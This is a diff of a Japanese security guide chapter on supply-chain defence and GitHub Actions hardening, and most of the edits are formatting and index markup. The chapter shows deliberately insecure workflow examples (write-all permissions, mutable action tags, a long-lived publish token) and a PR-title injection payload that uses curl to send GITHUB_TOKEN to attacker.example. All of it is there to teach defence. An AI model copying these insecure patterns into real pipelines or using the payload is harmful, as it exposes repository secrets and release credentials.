@@ -4,7 +4,7 @@ description: 依存関係・CI・配布経路のエンドツーエンド脅威�
 lang: ja
 author: Sorane Security Architecture Working Group
 date: "2027-01-01"
-status: living
+status: published
 ---
 
 # 第8章 ソフトウェアサプライチェーン防衛と再現可能ビルド
@@ -15,7 +15,7 @@ status: living
 
 ## 8.1 事故シナリオ：「アプリ本体は鉄壁だった」CLI がビルドパイプラインから乗っ取られるまで
 
-ある開発チームが、第 5〜7 章のプラクティスを忠実に守り、Rust の `#![forbid(unsafe_code)]`・境界付きパーサ・ファジングまで備えた堅牢な公文書検証 CLI を開発しました。アプリケーションのコードレビューも丁寧で、既知の脆弱性もゼロです。
+ある開発チームが、第 5〜7 章のプラクティスを忠実に守り、Rust の `#![forbid(unsafe_code)]`・境界付きパーサ・[ファジング]{.index term="ファジング (Fuzzing)" sort="ふぁじんぐ"}まで備えた堅牢な公文書検証 CLI を開発しました。アプリケーションのコードレビューも丁寧で、既知の脆弱性もゼロです。
 
 残るは自動リリースの整備だけでした。リリースタグを打ったら Linux / macOS 向けバイナリをビルドして公開する GitHub Actions ワークフローを、AI と公式サンプルを見ながら半日で組み上げます。どの設定も、世の中のオープンソースリポジトリで毎日のように見かける「普通の書き方」ばかりでした。サードパーティの Action は公式ドキュメントどおり `actions/checkout@v4` のようにメジャーバージョンタグで参照し、ワークフロー先頭の `permissions` は書き忘れて既定のまま（または「権限エラーが面倒だから」と `write-all`）にしました。フロントエンド同梱スクリプトの取得は `npm install`、パッケージ公開には以前取得した長期の `PUBLISH_TOKEN` をリポジトリシークレットへ保存します。さらに「バイナリさえ配布ページに置けばユーザーはすぐ使える」と考え、チェックサムや署名検証手順は後回しにしました。
 
@@ -52,7 +52,7 @@ src -> audit -> build -> obs -> sign -> verify
 ## 8.3 CI/CD ハードニング実践（Before / After と 5 つの組織原則）
 
 :::{note} 攻撃の仕組み: pull_request_target 注入と依存ハイジャック
-GitHub Actions の通常の `pull_request` はフォーク元からの PR にシークレットを渡しませんが、`pull_request_target` はベースリポジトリ側の特権とシークレットを持ったまま動きます。そこに外部 PR のコードをチェックアウトして実行したり、PR タイトルをシェル変数へ直接展開したりすると、外部から本番デプロイ鍵を盗めます。また **タイポスクワッティング**や**再現不能ビルド**は、似た名前の偽パッケージやビルド途中の改ざんを通じて正規バイナリへ裏口を混ぜる手口であり、SHA 固定・SLSA 来歴・再現可能ビルドで封じます。
+GitHub Actions の通常の `pull_request` はフォーク元からの PR にシークレットを渡しませんが、`pull_request_target` はベースリポジトリ側の特権とシークレットを持ったまま動きます。そこに外部 PR のコードをチェックアウトして実行したり、PR タイトルをシェル変数へ直接展開したりすると、外部から本番デプロイ鍵を盗めます。また **タイポスクワッティング**や**再現不能ビルド**は、似た名前の偽パッケージやビルド途中の改ざんを通じて正規バイナリへ裏口を混ぜる手口であり、SHA 固定・[SLSA]{.index term="SLSA v1.1" sort="slsa"} 来歴・[再現可能ビルド]{.index term="再現可能ビルド" sort="さいげんかのうびるど"}で封じます。
 :::
 
 GitHub Actions を例に、ありがちな危険なリリースワークフローと堅牢化後のワークフローを順番に比較してみましょう（GitLab CI や Cloud Build など他の基盤でも、権限最小化・不変ダイジェスト固定・[[term:oidc]]・Egress 制限という原則は完全に同じです）。
@@ -64,19 +64,19 @@ name: Release
 on:
   push:
     tags: ["v*"]
-# ❌ 既定または write-all の過剰権限
+# NG: 既定または write-all の過剰権限
 permissions: write-all
 
 jobs:
   release:
     runs-on: ubuntu-latest
     steps:
-      # ❌ 可変タグ参照（上流タグ差し替えで即座に任意コード実行）
+      # NG: 可変タグ参照（上流タグ差し替えで即座に任意コード実行）
       - uses: actions/checkout@v4
-      # ❌ ロック無視の再解決（ビルドごとに別バージョンが混入し得る）
+      # NG: ロック無視の再解決（ビルドごとに別バージョンが混入し得る）
       - run: npm install
       - run: cargo build --release
-      # ❌ 長寿命の静的トークンに依存（窃取されると永久に公開可能）
+      # NG: 長寿命の静的トークンに依存（窃取されると永久に公開可能）
       - env:
           PUBLISH_TOKEN: ${{ secrets.LONG_LIVED_NPM_TOKEN }}
         run: npm publish
@@ -85,7 +85,7 @@ jobs:
 ここに加えて、PR 向けワークフローでよく踏まれる致命的な罠が **`pull_request_target` と式展開インジェクション**です。フォークからの PR タイトルやブランチ名をシェルへ直接展開してしまうと、リポジトリの書き込み権限やシークレットを丸ごと奪われます。
 
 ```yaml title="bad/.github/workflows/pr-comment.yml"
-# ❌ 危険: pull_request_target でフォーク PR 文字列を直接シェル展開
+# NG: 危険: pull_request_target でフォーク PR 文字列を直接シェル展開
 on: pull_request_target
 jobs:
   greet:
@@ -97,7 +97,7 @@ jobs:
 攻撃者が PR タイトルに `"; curl https://attacker.example?t=$GITHUB_TOKEN #` と書くだけで、`run:` スクリプトの構文そのものが書き換えられます。外部由来のコンテキスト値は必ず `env:` を経由して環境変数として渡し、シェル内では `"$PR_TITLE"` のように引用してデータと命令を分離します（第 5 章の原理そのものです）。
 
 ```yaml title="good/.github/workflows/pr-comment.yml"
-# ✅ 安全: 読取専用の pull_request イベント + env 経由でデータと命令を分離
+# OK: 安全: 読取専用の pull_request イベント + env 経由でデータと命令を分離
 on: pull_request
 permissions:
   contents: read
@@ -118,7 +118,7 @@ on:
   push:
     tags: ["v*.*.*"]
 
-# ✅ トップレベルは常に最小（読取専用）に固定し、必要なジョブだけ個別に足す
+# OK: トップレベルは常に最小（読取専用）に固定し、必要なジョブだけ個別に足す
 permissions:
   contents: read
 
@@ -129,11 +129,11 @@ jobs:
       contents: read
       id-token: write # OIDC 短命トークンが必要なジョブのみ付与
     steps:
-      # ✅ 40 桁コミット SHA で完全固定（可読性のためコメントに版数を併記）
+      # OK: 40 桁コミット SHA で完全固定（可読性のためコメントに版数を併記）
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
         with:
           persist-credentials: false # 後続ステップへ GitHub トークンを残さない
-      # ✅ ロックファイル厳格一致で再解決と意図しない更新を防ぐ
+      # OK: ロックファイル厳格一致で再解決と意図しない更新を防ぐ
       - run: npm ci
       - run: cargo build --locked --release
       - run: sha384sum dist/* > SHA384SUMS.txt
@@ -202,7 +202,7 @@ confidence-threshold = 0.8
 
 - **[[term:sbom]]（CycloneDX 1.6 / SPDX）**: 製品に含まれる全ソフトウェア部品の機械可読な「成分表」。新しい CVE が公表されたとき、影響調査を数日ではなく数分で終わらせる土台になります。
 - **[[term:cbom]]**: 使用する暗号アルゴリズム・鍵・プロトコルの台帳（第 6 章の 3 段階サンセットと連動）。
-- **[[term:vex]]（OASIS CSAF 2.0）**: SBOM に既知 CVE を含む部品が載っていても、「当社の使い方ではその関数は呼ばれない／境界で遮断されており影響しない」ことを機械可読で表明する「診断書」です。VEX がないと、顧客のセキュリティ部門から「影響ゼロの CVE」に対する緊急確認メールが毎週殺到し、双方の運用が疲弊します。
+- **[[term:vex]]（OASIS CSAF 2.0）**: [SBOM]{.index term="SBOM" sort="sbom"} に既知 CVE を含む部品が載っていても、「当社の使い方ではその関数は呼ばれない／境界で遮断されており影響しない」ことを機械可読で表明する「診断書」です。[VEX]{.index term="VEX" sort="vex"} がないと、顧客のセキュリティ部門から「影響ゼロの CVE」に対する緊急確認メールが毎週殺到し、双方の運用が疲弊します。
 
 さらに EU CRA（サイバーレジリエンス法）などの規制環境では、製品ライフサイクルを通じて SBOM・VEX・脆弱性報告窓口（`security.txt` 等）を維持する義務が現実のものとなっています。ビルド時に自動生成・署名する仕組みを最初から入れておけば、コンプライアンス対応は「四半期末の苦行」ではなく「毎回のリリースの副産物」になります。
 
@@ -226,7 +226,7 @@ confidence-threshold = 0.8
 
 ### SLSA L3 を初日から全部やろうとして挫折しないために
 
-現場では「うちのチーム人数で独立 Observer や完全な再現可能ビルドまで初日から組めるだろうか」という現実的な悩みもよく聞かれます。答えは **「適合ティア（第 1 章）に沿って段階導入する」** ことです。まずは全リポジトリで 40 桁 SHA 固定・最小権限・ロックビルド・Gitleaks / zizmor / OSV-Scanner を固め、次に **Tier 1 / Tier 2 の重要コンポーネント**（認証基盤・配布 CLI・コア Wasm）から [[term:oidc]] Trusted Publishing・[[term:slsa]] v1.1 Build L3 来歴・再現可能ビルド・耐量子署名へ引き上げます。基盤となる CI テンプレート（付録 C.2）を一度整えれば、2 つ目以降のリポジトリへの横展開コストは劇的に下がります。
+現場では「うちのチーム人数で独立 Observer や完全な再現可能ビルドまで初日から組めるだろうか」という現実的な悩みもよく聞かれます。答えは **「適合ティア（第 1 章）に沿って段階導入する」** ことです。まずは全リポジトリで 40 桁 SHA 固定・最小権限・ロックビルド・[Gitleaks]{.index term="Gitleaks" sort="gitleaks"} / [zizmor]{.index term="zizmor" sort="zizmor"} / OSV-Scanner を固め、次に **Tier 1 / Tier 2 の重要コンポーネント**（認証基盤・配布 CLI・コア Wasm）から [[term:oidc]] Trusted Publishing・[[term:slsa]] v1.1 Build L3 来歴・再現可能ビルド・耐量子署名へ引き上げます。基盤となる CI テンプレート（付録 C.2）を一度整えれば、2 つ目以降のリポジトリへの横展開コストは劇的に下がります。
 
 ### 利用者・導入側の検証コマンド
 
@@ -266,7 +266,7 @@ node scripts/release-pqc-sign.mjs verify \
 ## 8.7 参考文献・関連標準
 
 - SLSA（Supply-chain Levels for Software Artifacts）v1.1 Specification
-- in-toto Attestation Framework
+- [in-toto]{.index term="in-toto Provenance" sort="in-toto"} Attestation Framework
 - Reproducible Builds（`SOURCE_DATE_EPOCH` / 再現可能ビルド指針）
-- CycloneDX 1.6（SBOM / CBOM）・OASIS CSAF 2.0（VEX）
+- CycloneDX 1.6（SBOM / [CBOM]{.index term="CBOM (CycloneDX 1.6)" sort="cbom"}）・OASIS CSAF 2.0（VEX）
 - GitHub Actions Security Hardening Guide / `zizmor` / OSV-Scanner / `cargo deny`
